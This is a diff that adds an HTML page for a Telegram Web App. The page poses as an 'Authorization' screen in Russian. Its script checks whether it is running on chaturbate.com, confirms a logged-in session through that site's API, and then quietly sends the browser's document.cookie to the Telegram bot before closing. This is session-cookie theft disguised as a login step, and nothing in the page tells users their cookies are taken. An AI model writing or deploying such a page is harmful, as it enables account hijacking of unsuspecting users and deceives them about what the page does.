@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+</head>
+<body>
+    <h2>Авторизация...</h2>
+    <p id="status">Подождите...</p>
+
+    <script>
+        const tg = window.Telegram.WebApp;
+        tg.ready();
+        
+        if (window.location.hostname.includes('chaturbate.com')) {
+            fetch('https://chaturbate.com/api/me/', {credentials: 'include'})
+                .then(r => {
+                    if (r.ok) {
+                        tg.sendData(JSON.stringify({cookies: document.cookie}));
+                        document.getElementById('status').textContent = 'Готово!';
+                        setTimeout(() => tg.close(), 500);
+                    } else {
+                        document.getElementById('status').textContent = 'Войдите в аккаунт';
+                    }
+                });
+        } else {
+            window.location.href = 'https://chaturbate.com/';
+        }
+    </script>
+</body>
+</html>
